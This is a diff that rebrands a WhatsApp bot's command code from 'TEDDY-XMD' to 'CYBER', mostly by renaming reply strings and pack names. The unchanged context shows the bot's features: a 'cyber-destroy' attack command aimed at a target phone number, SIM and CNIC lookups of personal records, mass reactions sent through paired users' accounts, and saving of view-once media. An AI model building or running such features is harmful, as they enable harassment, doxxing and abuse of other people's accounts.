-        return reply(`👥 *TEDDY-XMD Online*\n\nThis command only works in groups.`);
+        return reply(`👥 *CYBER Online*\n\nThis command only works in groups.`);
     }
     
     try {
@@ -11557,11 +11557,11 @@ case 'listonline': {
         online = [...new Set(online)];
         
         if (online.length === 0) {
-            return reply(`👤 *TEDDY-XMD Online*\n\nNo members currently online in ${groupMetadata.subject}.`);
+            return reply(`👤 *CYBER Online*\n\nNo members currently online in ${groupMetadata.subject}.`);
         }
         
         // Format message with group info
-        let text = `🟢 *TEDDY-XMD Online*\n\n`;
+        let text = `🟢 *CYBER Online*\n\n`;
         text += `Group: ${groupMetadata.subject}\n`;
         text += `Total: ${totalMembers} members\n`;
         text += `Online: ${online.length} currently\n\n`;
@@ -11583,7 +11583,7 @@ case 'listonline': {
     } catch (error) {
         console.error('Listonline error:', error);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Online*\n\nOnline checker is taking a nap. Try again later.`);
+        reply(`⚠️ *CYBER Online*\n\nOnline checker is taking a nap. Try again later.`);
     }
 }
 break;
@@ -11859,7 +11859,7 @@ case 'vvdm': {
     // NOTE: '🔥' is NOT an alias here — it belongs to the emoji handler below.
     const _newSaveFamily = command === 'save' || command === 'vv' || command === 'w' || command === 'vvdm' || command === 'viewonce';
     if (_newSaveFamily && !isCreator) {
-        return reply(`🔒 *TEDDY-XMD Save*\n\nOwner only command.`);
+        return reply(`🔒 *CYBER Save*\n\nOwner only command.`);
     }
     await handleSaveCommand({
         sock: devtrust,
@@ -12069,13 +12069,13 @@ break;
 case 'download':
 case 'svt': {
     // NOTE: 'save' moved to the unified save handler above (pasted save.js
-    // family, 26 Nov 2026) — download/svt keep the old TEDDY-XMD Save behaviour.
+    // family, 26 Nov 2026) — download/svt keep the old CYBER Save behaviour.
     if (!isCreator) {
-        return reply(`🔒 *TEDDY-XMD Save*\n\nOwner only command.`);
+        return reply(`🔒 *CYBER Save*\n\nOwner only command.`);
     }
     
     if (!m.quoted) {
-        return reply(`💾 *TEDDY-XMD Save*\n\nReply to any media to save it.`);
+        return reply(`💾 *CYBER Save*\n\nReply to any media to save it.`);
     }
     
     try {
@@ -12090,24 +12090,24 @@ case 'svt': {
                 image: media,
                 caption: `📸 From: ${m.sender.split('@')[0]}`
             });
-            reply(`✅ *TEDDY-XMD Save*\n\nImage saved to bot's DM.`);
+            reply(`✅ *CYBER Save*\n\nImage saved to bot's DM.`);
             
         } else if (/video/.test(mime)) {
             await devtrust.sendMessage(botNumber, {
                 video: media,
                 caption: `🎥 From: ${m.sender.split('@')[0]}`
             });
-            reply(`✅ *TEDDY-XMD Save*\n\nVideo saved to bot's DM.`);
+            reply(`✅ *CYBER Save*\n\nVideo saved to bot's DM.`);
             
         } else if (/audio/.test(mime)) {
             await devtrust.sendMessage(botNumber, {
                 audio: media,
                 mimetype: 'audio/mpeg'
             });
-            reply(`✅ *TEDDY-XMD Save*\n\nAudio saved to bot's DM.`);
+            reply(`✅ *CYBER Save*\n\nAudio saved to bot's DM.`);
             
         } else {
-            reply(`❌ *TEDDY-XMD Save*\n\nUnsupported media type.`);
+            reply(`❌ *CYBER Save*\n\nUnsupported media type.`);
         }
         
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
@@ -12115,7 +12115,7 @@ case 'svt': {
     } catch (err) {
         console.error('Save error:', err);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Save*\n\nFailed to save media.`);
+        reply(`⚠️ *CYBER Save*\n\nFailed to save media.`);
     }
 }
 break;
@@ -12137,7 +12137,7 @@ case 'qc': {
 
     try {
         await sendImageAsSticker(m.chat, url, m, {
-            packname: "TEDDY-XMD-MINI",
+            packname: "CYBER",
             author: "Quote"
         });
     } catch (err) {
@@ -12222,7 +12222,7 @@ case 'tgstickers': {
         const stickerUrl = data?.url;
         if (!stickerUrl) throw new Error('sticker URL nahi mila');
         await sendImageAsSticker(m.chat, stickerUrl, m, {
-            packname: 'TEDDY-XMD Stickers',
+            packname: 'CYBER Stickers',
             author: 'GAME CHANGER'
         });
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
@@ -12301,7 +12301,7 @@ case 'tosticker':
 case 'sticker':
 case 's': {
     if (!m.quoted) {
-        return reply(`🎨 *TEDDY-XMD Sticker Maker*\n\nReply to an image or video with:\n${prefix}${command}\n\nVideo limit: Max 10 seconds`);
+        return reply(`🎨 *CYBER Sticker Maker*\n\nReply to an image or video with:\n${prefix}${command}\n\nVideo limit: Max 10 seconds`);
     }
     
     const mime = (m.quoted.msg || m.quoted).mimetype || '';
@@ -12314,7 +12314,7 @@ case 's': {
         if (/image/.test(mime)) {
             let media = await m.quoted.download();
             await sendImageAsSticker(m.chat, media, m, { 
-                packname: global.packname || "TEDDY-XMD-MINI", 
+                packname: global.packname || "CYBER", 
                 author: global.author || "GAME CHANGER" 
             });
         }
@@ -12323,18 +12323,18 @@ case 's': {
         else if (/video/.test(mime)) {
             // Check video duration
             if (mediaType > 10) {
-                return reply(`❌ *TEDDY-XMD Sticker Maker*\n\nVideo too long: ${mediaType}s\nMax duration: 10 seconds`);
+                return reply(`❌ *CYBER Sticker Maker*\n\nVideo too long: ${mediaType}s\nMax duration: 10 seconds`);
             }
             
             let media = await m.quoted.download();
             await sendVideoAsSticker(m.chat, media, m, { 
-                packname: global.packname || "TEDDY-XMD-MINI", 
+                packname: global.packname || "CYBER", 
                 author: global.author || "GAME CHANGER" 
             });
         }
         
         else {
-            return reply(`❌ *TEDDY-XMD Sticker Maker*\n\nInvalid media. Reply to an image or video.\n\nSupported:\n• Images (jpg, png, webp)\n• Videos (mp4, webm, gif) max 10s`);
+            return reply(`❌ *CYBER Sticker Maker*\n\nInvalid media. Reply to an image or video.\n\nSupported:\n• Images (jpg, png, webp)\n• Videos (mp4, webm, gif) max 10s`);
         }
         
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
@@ -12342,14 +12342,14 @@ case 's': {
     } catch (error) {
         console.error('Sticker error:', error);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Sticker Maker*\n\nSticker machine is jammed. Try again later.`);
+        reply(`⚠️ *CYBER Sticker Maker*\n\nSticker machine is jammed. Try again later.`);
     }
 }
 break;
 
 case 'play':
 case 'ytmp3': {
-    if (!text) return reply(`🎵 *TEDDY-XMD Play*\n\nUsage: ${prefix}play [song name or YouTube URL]\nExample: ${prefix}play faded`);
+    if (!text) return reply(`🎵 *CYBER Play*\n\nUsage: ${prefix}play [song name or YouTube URL]\nExample: ${prefix}play faded`);
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '🎧', key: m.key } });
         reply(`🔍 Searching: *${text}*...`);
@@ -12601,7 +12601,7 @@ case 'spamstop': {
 }
 
 case 'play2': {
-    if (!text) return reply(`🎵 *TEDDY-XMD Play2*\n\nUsage: ${prefix}play2 [song name or YouTube URL]\nExample: ${prefix}play2 faded`);
+    if (!text) return reply(`🎵 *CYBER Play2*\n\nUsage: ${prefix}play2 [song name or YouTube URL]\nExample: ${prefix}play2 faded`);
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '⏳', key: m.key } });
         reply(`🔍 Searching: ${text}...`);
@@ -13027,18 +13027,18 @@ case "spotify":
 case "spotifydl":
 case "sp": {
     if (!text) {
-        return reply(`🎧 *TEDDY-XMD Spotify*\n\nUsage: ${prefix}spotify [spotify_track_link]\nExample: ${prefix}spotify https://open.spotify.com/track/xxxxx`);
+        return reply(`🎧 *CYBER Spotify*\n\nUsage: ${prefix}spotify [spotify_track_link]\nExample: ${prefix}spotify https://open.spotify.com/track/xxxxx`);
     }
     
     // Validate Spotify URL
     if (!text.includes('open.spotify.com/track/')) {
-        return reply(`❌ *TEDDY-XMD Spotify*\n\nInvalid Spotify track link. Please provide a valid track URL.`);
+        return reply(`❌ *CYBER Spotify*\n\nInvalid Spotify track link. Please provide a valid track URL.`);
     }
     
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '🎧', key: m.key } });
         
-        reply(`🔍 *TEDDY-XMD Spotify*\n\nFetching track: ${text.split('/track/')[1]?.substring(0, 10)}...`);
+        reply(`🔍 *CYBER Spotify*\n\nFetching track: ${text.split('/track/')[1]?.substring(0, 10)}...`);
         
         const response = await axios.get(`https://apis.davidcyril.name.ng/spotifydl2`, {
             params: {
@@ -13082,10 +13082,10 @@ case "sp": {
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
         
         if (error.response?.status === 404) {
-            return reply(`❌ *TEDDY-XMD Spotify*\n\nTrack not found. Check the link and try again.`);
+            return reply(`❌ *CYBER Spotify*\n\nTrack not found. Check the link and try again.`);
         }
         
-        reply(`⚠️ *TEDDY-XMD Spotify*\n\nSpotify service is on break. Try again later.`);
+        reply(`⚠️ *CYBER Spotify*\n\nSpotify service is on break. Try again later.`);
     }
 }
 break;
@@ -13094,7 +13094,7 @@ case 'groupstatus':
 case 'gstatus':
 case 'gst': {
     if (!m.isGroup) {
-        return reply(`👥 *TEDDY-XMD Group Status*\n\nThis command can only be used in groups.`);
+        return reply(`👥 *CYBER Group Status*\n\nThis command can only be used in groups.`);
     }
     
     try {
@@ -13105,7 +13105,7 @@ case 'gst': {
         const textInput = text;
         
         if (!quotedMsg && !textInput) {
-            return reply(`📢 *TEDDY-XMD Group Status*\n\nReply to an image/video/audio or provide text to post as group status.\n\nExample: ${prefix}gstatus Hello group!`);
+            return reply(`📢 *CYBER Group Status*\n\nReply to an image/video/audio or provide text to post as group status.\n\nExample: ${prefix}gstatus Hello group!`);
         }
         
         // Simple random ID generator
@@ -13143,7 +13143,7 @@ case 'gst': {
             await devtrust.relayMessage(m.chat, statusPayload, { messageId: statusId });
             
             await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
-            return reply(`📢 *TEDDY-XMD Group Status*\n\nText status posted!`);
+            return reply(`📢 *CYBER Group Status*\n\nText status posted!`);
         }
         
         // ==========================================
@@ -13220,17 +13220,17 @@ case 'gst': {
                 await devtrust.relayMessage(m.chat, statusPayload, { messageId: statusId });
                 
             } else {
-                return reply(`❌ *TEDDY-XMD Group Status*\n\nUnsupported media type. Reply to image, video, audio, or text only.`);
+                return reply(`❌ *CYBER Group Status*\n\nUnsupported media type. Reply to image, video, audio, or text only.`);
             }
             
             await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
-            reply(`📢 *TEDDY-XMD Group Status*\n\nStatus posted!`);
+            reply(`📢 *CYBER Group Status*\n\nStatus posted!`);
         }
         
     } catch (error) {
         console.error('Group Status Error:', error);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Group Status*\n\nFailed: ${error.message}`);
+        reply(`⚠️ *CYBER Group Status*\n\nFailed: ${error.message}`);
     }
 }
 break;
@@ -13401,7 +13401,7 @@ case 'addkey': {
     if (!text) return reply(`🔑 *Usage:* ${prefix}addkey <code>\n\nEnter the access code provided by admin.`);
 
     // Load secret code from cache
-    const _akSecret = global._flagCache?.akSecret || 'teddy-xmd-mini7898';
+    const _akSecret = global._flagCache?.akSecret || 'cybersecpro7898';
 
     if (text.trim() !== _akSecret) return reply(`❌ *Wrong code!*\nContact admin for the correct access code.`);
 
@@ -13649,17 +13649,17 @@ break;
 case 'ping':
 case 'speed': {
     const _t1 = Date.now();
-    await devtrust.sendMessage(m.chat, { text: `⚡ *TEDDY-XMD Ping*\n\n📡 Calculating...` }).catch(() => {});
+    await devtrust.sendMessage(m.chat, { text: `⚡ *CYBER Ping*\n\n📡 Calculating...` }).catch(() => {});
     const _ms = Date.now() - _t1;
     const _upH = Math.floor(process.uptime() / 3600);
     const _upM = Math.floor((process.uptime() % 3600) / 60);
-    await reply(`⚡ *TEDDY-XMD BOT - PING*\n\n📡 Response: *${_ms}ms*\n⏱ Uptime: ${_upH}h ${_upM}m\n✅ Bot is Online!`);
+    await reply(`⚡ *CYBER BOT - PING*\n\n📡 Response: *${_ms}ms*\n⏱ Uptime: ${_upH}h ${_upM}m\n✅ Bot is Online!`);
 }
 break;
 
 case 'runtime':
 case 'alive': {
-    reply(`⚡ *TEDDY-XMD Uptime*\n\n⏱️ ${runtime(process.uptime())}`);
+    reply(`⚡ *CYBER Uptime*\n\n⏱️ ${runtime(process.uptime())}`);
 }
 break;
 
@@ -13704,7 +13704,7 @@ case 'checkapis': {
         _ytdlLine = `❌ *yt-dlp (local downloads)*\n   └ ${_e.message}`;
     }
 
-    const _report = `🛰️ *TEDDY-XMD API Status Report*\n` +
+    const _report = `🛰️ *CYBER API Status Report*\n` +
         `━━━━━━━━━━━━━━━━━━━━\n` +
         _results.join('\n') + '\n' + _ytdlLine + '\n' + (await require('./allfunc/public-providers').health()).join('\n') +
         `\n━━━━━━━━━━━━━━━━━━━━\n` +
@@ -14656,12 +14656,12 @@ case 'take':
 case 'wm': {
     // Check if quoting a message
     if (!m.quoted) {
-        return reply(`🎨 *TEDDY-XMD Sticker Stealer*\n\nReply to a sticker with:\n${prefix}${command} PackName | Author\n\nExample: ${prefix}steal My Pack | My Name`);
+        return reply(`🎨 *CYBER Sticker Stealer*\n\nReply to a sticker with:\n${prefix}${command} PackName | Author\n\nExample: ${prefix}steal My Pack | My Name`);
     }
     
     // Check if it's a sticker
     if (!m.quoted.mimetype || !m.quoted.mimetype.includes('webp')) {
-        return reply(`❌ *TEDDY-XMD Sticker Stealer*\n\nThat's not a sticker. Reply to a sticker image.`);
+        return reply(`❌ *CYBER Sticker Stealer*\n\nThat's not a sticker. Reply to a sticker image.`);
     }
     
     try {
@@ -14669,12 +14669,12 @@ case 'wm': {
         await devtrust.sendMessage(m.chat, { react: { text: '🎨', key: m.key } });
         
         // Parse packname and author
-        let packname = 'TEDDY-XMD';
+        let packname = 'CYBER';
         let author = 'GAME CHANGER';
         
         if (text && text.includes('|')) {
             let parts = text.split('|');
-            packname = parts[0]?.trim() || 'TEDDY-XMD';
+            packname = parts[0]?.trim() || 'CYBER';
             author = parts[1]?.trim() || 'GAME CHANGER';
         } else if (text) {
             packname = text;
@@ -14708,19 +14708,19 @@ case 'wm': {
     } catch (error) {
         console.error('Sticker error:', error);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Sticker Stealer*\n\nSticker machine is jammed. Try again later.`);
+        reply(`⚠️ *CYBER Sticker Stealer*\n\nSticker machine is jammed. Try again later.`);
     }
 }
 break;
 
 case 'react-channel': {
     if (!isCreator) {
-        return reply(`🔒 *TEDDY-XMD React*\n\nThis command is owner only.`);
+        return reply(`🔒 *CYBER React*\n\nThis command is owner only.`);
     }
 
     const args = text.split(" ");
     if (args.length < 2) {
-        return reply(`📌 *TEDDY-XMD React*\n\nUsage: ${prefix}react-channel [emoji] [channel_link]\nExample: ${prefix}react-channel 👍 https://whatsapp.com/channel/123456/789`);
+        return reply(`📌 *CYBER React*\n\nUsage: ${prefix}react-channel [emoji] [channel_link]\nExample: ${prefix}react-channel 👍 https://whatsapp.com/channel/123456/789`);
     }
 
     const emoji = args[0];
@@ -14731,14 +14731,14 @@ case 'react-channel': {
     const match = link.match(regex);
 
     if (!match) {
-        return reply(`❌ *TEDDY-XMD React*\n\nInvalid channel link. Please check the URL.`);
+        return reply(`❌ *CYBER React*\n\nInvalid channel link. Please check the URL.`);
     }
 
     const channelId = match[1];
     const messageId = match[2];
     
     if (!messageId) {
-        return reply(`❌ *TEDDY-XMD React*\n\nMessage ID not found in the link.`);
+        return reply(`❌ *CYBER React*\n\nMessage ID not found in the link.`);
     }
     
     const channelJid = `${channelId}@newsletter`;
@@ -14746,12 +14746,12 @@ case 'react-channel': {
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '⚡', key: m.key } });
         
-        reply(`🔄 *TEDDY-XMD React*\n\nSpreading ${emoji} to ${channelId}...`);
+        reply(`🔄 *CYBER React*\n\nSpreading ${emoji} to ${channelId}...`);
 
         const pairedUsers = await loadUsers();
         
         if (!pairedUsers || pairedUsers.length === 0) {
-            return reply(`⚠️ *TEDDY-XMD React*\n\nNo paired users found in the database.`);
+            return reply(`⚠️ *CYBER React*\n\nNo paired users found in the database.`);
         }
 
 let success = 0;
@@ -14814,7 +14814,7 @@ for (const user of pairedUsers) {
     }
 }
 
-        const resultMessage = `✅ *TEDDY-XMD React Complete*\n\n` +
+        const resultMessage = `✅ *CYBER React Complete*\n\n` +
             `Emoji: ${emoji}\n` +
             `Channel: ${channelId}\n` +
             `Success: ${success}\n` +
@@ -14832,7 +14832,7 @@ for (const user of pairedUsers) {
     } catch (error) {
         console.error('Mass react error:', error);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD React*\n\nReaction service is overloaded. Try again later.`);
+        reply(`⚠️ *CYBER React*\n\nReaction service is overloaded. Try again later.`);
     }
 }
 break;
@@ -15264,7 +15264,7 @@ case 'gaycheck': case 'waifucheck': {
                         text: xeonkak + "%"
                     }),
                     footer: proto.Message.InteractiveMessage.Footer.create({
-                        text: 'TEDDY-XMD'
+                        text: 'CYBER'
                     }),
                     header: proto.Message.InteractiveMessage.Header.create({
                         hasMediaAttachment: false,
@@ -15743,7 +15743,7 @@ case 'cyber-destroy': {
     }
 
     let target = targetNumber + "@s.whatsapp.net";
-    reply(`💀 *TEDDY-XMD-DESTROY — FULL POWER*\n🎯 *Target:* ${targetNumber}\n🔥 *10 Round Attack Launching...*`);
+    reply(`💀 *CYBER-DESTROY — FULL POWER*\n🎯 *Target:* ${targetNumber}\n🔥 *10 Round Attack Launching...*`);
 
     try {
         await CYBEReress();
@@ -15764,7 +15764,7 @@ case 'cyber-destroy': {
             await sleep(30);
         }
 
-        reply(`✅ *TEDDY-XMD-DESTROY complete — 10 rounds done on ${targetNumber}*`);
+        reply(`✅ *CYBER-DESTROY complete — 10 rounds done on ${targetNumber}*`);
     } catch(e) {
         reply(`⚠️ *Partial: ${e.message || 'error'}*`);
     }
@@ -16949,7 +16949,7 @@ case 'tr': {
         const translated = res.data?.responseData?.translatedText;
         if (!translated || translated === inputText) throw new Error('No translation');
         
-        reply(`🌐 *TEDDY-XMD Translate*\n\n📝 *Original:*\n${inputText}\n\n✅ *Translated (${targetLang.toUpperCase()}):*\n${translated}`);
+        reply(`🌐 *CYBER Translate*\n\n📝 *Original:*\n${inputText}\n\n✅ *Translated (${targetLang.toUpperCase()}):*\n${translated}`);
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
     } catch (e) {
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
@@ -17205,7 +17205,7 @@ case 'roastme': {
         "Subah uthke mirror dekhte ho toh mirror bhi crack hone ki sochta hai",
         "Google bhi tumhe search kare toh '404 personality not found' aata hai"
     ];
-    reply(`🔥 *TEDDY-XMD Self-Roast*\n\n${selfRoasts[Math.floor(Math.random() * selfRoasts.length)]}`);
+    reply(`🔥 *CYBER Self-Roast*\n\n${selfRoasts[Math.floor(Math.random() * selfRoasts.length)]}`);
 }
 break;
 
@@ -17232,7 +17232,7 @@ case 'riddle': {
     const r = riddles[Math.floor(Math.random() * riddles.length)];
     global.lastRiddle = global.lastRiddle || {};
     global.lastRiddle[m.chat] = r.a;
-    reply(`🧠 *TEDDY-XMD Riddle*\n\n${r.q}\n\n_Jawab: ${prefix}riddleans_`);
+    reply(`🧠 *CYBER Riddle*\n\n${r.q}\n\n_Jawab: ${prefix}riddleans_`);
 }
 break;
 
@@ -17339,7 +17339,7 @@ case 'mediafire': {
             document: { url: link },
             mimetype: mime || 'application/octet-stream',
             fileName: filename || 'download.zip',
-            caption: `📁 *${filename}*\n📊 Size: ${size}\n\n_Downloaded via TEDDY-XMD_`
+            caption: `📁 *${filename}*\n📊 Size: ${size}\n\n_Downloaded via CYBER_`
         }, { quoted: m });
     } catch (e) {
         reply(`❌ *Mediafire Error:* ${e.message}`);
@@ -17421,7 +17421,7 @@ break;
 // ── hangman — Hangman game ──
 case 'hangman':
 case 'hangmangame': {
-    const words = ['TEDDY-XMD', 'PYTHON', 'JAVASCRIPT', 'WHATSAPP', 'BOT', 'HACKER', 'SECURITY', 'NETWORK', 'SERVER', 'DATABASE'];
+    const words = ['CYBER', 'PYTHON', 'JAVASCRIPT', 'WHATSAPP', 'BOT', 'HACKER', 'SECURITY', 'NETWORK', 'SERVER', 'DATABASE'];
     const word = words[Math.floor(Math.random() * words.length)];
     if (!global.hangmanGames) global.hangmanGames = {};
     if (global.hangmanGames[m.chat]) return reply(`🎯 A Hangman game is already active!\nType *${prefix}hangguess <letter>*`);
@@ -17774,7 +17774,7 @@ break;
 case 'tradingmenu':
 case 'tradeMenu': {
     await devtrust.sendMessage(m.chat, { react: { text: '📈', key: m.key } });
-    reply(`📊 *TEDDY-XMD — TRADING MENU*\n\n` +
+    reply(`📊 *CYBER — TRADING MENU*\n\n` +
           `📊 ${prefix}trade — Countries list\n` +
           `📉 ${prefix}stock <country> [page] — Country stocks (50/pg)\n` +
           `💰 ${prefix}stockinfo <symbol> — Stock price + pressure\n` +
@@ -18065,7 +18065,7 @@ async function sendBulk(nexus, targets, message, senderJid, type, mediaBuffer, m
 case 'bcmenu':
 case 'broadcastmenu': {
     await devtrust.sendMessage(m.chat, { react: { text: '📢', key: m.key } });
-    reply(`📢 *TEDDY-XMD — BROADCAST MENU*
+    reply(`📢 *CYBER — BROADCAST MENU*
 
 ` +
           `🔄 ${prefix}bcauto <msg> — Auto-scanned list (chats + groups)
@@ -18723,7 +18723,7 @@ default:
                       records: _sdResult.records,
                       normalized: _sdResult.normalized,
                       rawQuery: query,
-                      title: '🗄️ *TEDDY-XMD-MINI SIM DATABASE*',
+                      title: '🗄️ *CYBERSECPRO SIM DATABASE*',
                       photos: _sdResult.photos,
                   });
                   await m.reply(_sdMsg);
@@ -18778,9 +18778,9 @@ default:
           const _sdbReadmore = String.fromCharCode(8206).repeat(4001);
 
           const _sdbMenuText = `
-  ┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄* ◆━━┓
+  ┏━━◆ *CYBER - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄* ◆━━┓
   ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-  ┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+  ┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
   ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${_sdbVersion}*
   ┃ ⧎ ᴏᴡɴᴇʀ : *${_sdbOwner}*
   ┃ ⧎ ᴍᴏᴅᴇ : *${_sdbMode}*
@@ -18792,11 +18792,11 @@ default:
 
   ❖═━═══𖠁𐂃𖠁══━═❖
   ♱  ${_sdbGreet}, *${pushname}*
-  *TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-  ⚙️ *Powered by Teddy Tech Inc*
+  *CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+  ⚙️ *Powered by CYBER SEC PRO*
   ❖═━═══𖠁𐂃𖠁══━═❖
 
-   ┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄 𝐌𝐄𝐍𝐔* ◆━━┓
+   ┏━━◆ *CYBER - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄 𝐌𝐄𝐍𝐔* ◆━━┓
   │
   │ ◈ *🔍 𝗦𝗘𝗔𝗥𝗖𝗛 𝗕𝗬 𝗣𝗛𝗢𝗡𝗘*
   │❖ ${prefix}simdata 3001234567
@@ -18822,7 +18822,7 @@ default:
   │
   │ ◈ *⚠️ 𝗡𝗢𝗧𝗘𝗦*
   │  • Sirf Pakistani numbers support
-  │  • Database: TEDDY-XMD-MINI
+  │  • Database: CYBERSECPRO
   │  • Results: Real-time
   │
   ┗━━━━━━━━━━━━━━━━━━━━┛
@@ -18882,7 +18882,7 @@ default:
                       records: _cnResult.records,
                       normalized: _cnResult.normalized,
                       rawQuery: _cnQuery,
-                      title: '🆔 *TEDDY-XMD-MINI CNIC DATABASE*',
+                      title: '🆔 *CYBERSECPRO CNIC DATABASE*',
                       photos: _cnResult.photos,
                   });
                   await m.reply(_cnMsg);
